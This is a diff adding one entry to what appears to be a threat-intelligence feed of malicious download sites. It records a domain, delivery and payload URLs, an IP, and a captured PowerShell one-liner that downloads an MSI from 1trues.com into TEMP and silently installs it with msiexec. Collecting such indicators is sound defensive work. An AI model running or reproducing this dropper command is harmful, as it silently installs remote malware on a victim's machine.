@@ -457,5 +457,24 @@
     ],
     "ReportId": "cmxpvd4u4012b0omlkw28r7tx",
     "ScannedAt": "2026-12-16T08:29:22.301000+00:00"
+  },
+  {
+    "UrlDomain": "whitestone.com.az",
+    "DeliveryUrl": [
+      "1trues.com"
+    ],
+    "PayloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "IP": [
+      "104.21.15.46"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "ReportId": "cmxpwkz6n01420omllo93ovtx",
+    "ScannedAt": "2026-12-16T09:03:27.827000+00:00"
   }
 ]
